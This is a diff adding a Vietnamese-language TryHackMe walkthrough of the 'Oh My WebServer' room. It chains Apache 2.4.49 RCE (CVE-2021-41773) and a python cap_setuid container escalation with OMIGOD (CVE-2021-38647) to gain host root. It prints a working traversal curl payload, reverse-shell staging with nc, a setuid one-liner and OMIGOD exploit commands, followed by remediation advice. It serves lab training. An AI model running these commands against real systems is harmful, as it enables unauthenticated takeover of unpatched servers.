@@ -1,0 +1,138 @@
+---
+title: 'Oh My WebServer'
+description: 'Apache 2.4.49 (CVE-2021-41773) cho RCE bên trong một Docker container; một capability python cap_setuid trở thành container-root, và host thật sau bridge chạy OMI (OMIGOD, CVE-2021-38647) bị đánh để có root không xác thực trên host.'
+date: 2026-03-03
+platform: tryhackme
+room: 'Oh My WebServer'
+roomUrl: 'https://tryhackme.com/room/ohmyweb'
+difficulty: medium
+tags:
+  - 'web'
+  - 'cve'
+  - 'rce'
+  - 'docker'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'insecure command execution'
+  - 'insecure privileged service'
+  - 'authentication bypass'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Oh My WebServer" trên TryHackMe — một chuỗi hai CVE. Apache 2.4.49 (CVE-2021-41773) cho thực thi mã bên trong một Docker container; một capability_ _`cap_setuid`_ _trên python khiến ta thành root trong container; và host thật, chỉ tiếp cận được trên Docker bridge, chạy OMI — nên OMIGOD (CVE-2021-38647) trao cho ta root không xác thực trên host._
+
+> Oh My WebServer là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Cả hai flag hiển thị dưới dạng `THM{<redacted>}` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Apache **2.4.49 (Unix)** trên 80 → **CVE-2021-41773** path-traversal RCE qua `/cgi-bin/` cho thực thi lệnh dưới `daemon` — bên trong một **Docker container** → thả một perl reverse shell → `getcap` tìm thấy **`/usr/bin/python3.7 = cap_setuid+ep`** → `python3 os.setuid(0)` khiến ta thành **root trong container** (user flag) → từ container, quét Docker host `172.17.0.1` lộ ra **cổng 5986** (OMI) → host là một máy Linux kiểu Azure chạy **OMI**, dính **OMIGOD (CVE-2021-38647)** → gửi một lệnh SOAP không xác thực để có **root trên host** (root flag) và một reverse shell.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy SSH và một Apache HTTP server mà phiên bản chính là toàn bộ gợi ý:
+
+```text
+22/tcp open  ssh   OpenSSH 8.2p1 Ubuntu
+80/tcp open  http  Apache httpd 2.4.49 ((Unix))
+```
+
+Apache **2.4.49** là build dính CVE-2021-41773 path-traversal/RCE, và `/cgi-bin/` có mặt.
+
+### **Lỗ hổng**
+
+Box này xếp chồng hai CVE qua một ranh giới tin cậy: một web RCE đưa bạn vào một container, và một dịch vụ quản lý phía host (OMI) cho root trên máy thật. Container là bước đệm, không phải đích.
+
+<Callout type="insight">
+
+Phần hay là nhận ra bạn đang trong một **Docker container** và host mới là mục tiêu. Container chỉ lộ cổng 80, nhưng quét Docker gateway `172.17.0.1` lộ ra **5986/OMI** bind trên host. Lỗi **OMIGOD** của OMI (CVE-2021-38647) coi một request với **header xác thực rỗng là root** — nên một message SOAP không xác thực duy nhất chạy lệnh dưới quyền root trên host. Một agent quản lý nhạt nhẽo, chỉ tiếp cận được từ bên trong, lại là viên ngọc thật.
+
+</Callout>
+
+### **Bước 1 — Apache 2.4.49 RCE → shell trong container**
+
+PoC công khai (EDB 50383) lạm dụng traversal để thực thi `/bin/sh`:
+
+```text
+curl 'http://$IP/cgi-bin/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/bin/sh' \
+  --data 'echo Content-Type: text/plain; echo; id'
+# uid=1(daemon) gid=1(daemon)
+```
+
+Dàn một perl reverse shell theo cùng cách (download, chmod, run) và bắt nó:
+
+```text
+nc -lvnp 4444   # -> shell as daemon inside container 4a70924bafa0
+```
+
+### **Bước 2 — python cap_setuid → root trong container (user flag)**
+
+```text
+daemon@container:/$ getcap -r / 2>/dev/null
+# /usr/bin/python3.7 = cap_setuid+ep
+daemon@container:/$ python3 -c 'import os; os.setuid(0); os.system("/bin/sh")'
+root@container:/# cat /root/user.txt   # THM{<redacted>}
+```
+
+### **Bước 3 — tìm OMI trên Docker host**
+
+Bên trong container, chỉ cổng 80 là local, nhưng Docker gateway tiếp cận được. Upload một `nmap` tĩnh và quét `172.17.0.1`:
+
+```text
+root@container:/tmp# ./nmap 172.17.0.1 -p- --min-rate 5000
+# 22/tcp open ssh ; 80/tcp open http ; 5986/tcp open  (OMI)
+```
+
+Cổng **5986** là OMI (Open Management Infrastructure), agent quản lý Azure Linux — mục tiêu OMIGOD.
+
+### **Bước 4 — OMIGOD (CVE-2021-38647) → root trên host (root flag)**
+
+Chạy PoC OMIGOD vào cổng OMI của host; một header auth rỗng chạy lệnh dưới quyền root:
+
+```text
+python3 exploit.py -t $IP -p 5986 -c 'id'
+# uid=0(root) gid=0(root)
+python3 exploit.py -t $IP -p 5986 -c 'cat /root/root.txt'
+# THM{<redacted>}
+# then stage a reverse shell the same way -> root shell on the host
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H`). Một kẻ tấn công chưa xác thực có RCE qua Apache 2.4.49 (CVE-2021-41773) và thành root trong container nhờ một `cap_setuid` cấp quá tay trên python. Dịch vụ OMI của host (CVE-2021-38647, OMIGOD) sau đó trao root không xác thực trên chính host — xâm phạm hoàn toàn cả container lẫn máy nền.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Vá Apache** (2.4.49/2.4.50 dính lỗi; cập nhật và tắt `mod_cgi`/`cgi-bin` nếu không dùng; không cho `require all granted` lên root hệ thống tệp).
+- **Không cấp** **`cap_setuid`** cho interpreter như python trong container; đó là root tức thì.
+- **Vá OMI** lên 1.6.8-1+ và **không phơi bày 5986 (OMI)**; firewall các cổng quản lý chỉ cho host tin cậy. OMIGOD xác thực một header rỗng là root.
+- **Siết ranh giới container** — container tiếp cận được một dịch vụ host đặc quyền; phân đoạn mạng Docker và hạ quyền các agent host.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Phiên bản là lỗ hổng.** Apache 2.4.49 là CVE-2021-41773; nhận ra ngay.
+- **`cap_setuid`** **trên python = root.** `getcap -r /` nằm trong mọi lượt enum container.
+- **Quét Docker gateway.** `172.17.0.1` thường lộ các dịch vụ host mà container tiếp cận được nhưng bạn thì không từ bên ngoài.
+- **OMIGOD là auth-bypass root.** Một header auth rỗng tới OMI chạy dưới root — một trong những CVE 2021 gọn nhất.
+
+Oh My WebServer là một chuỗi hai CVE sắc nét dạy tư duy container-tới-host. Cảm ơn đã đọc.
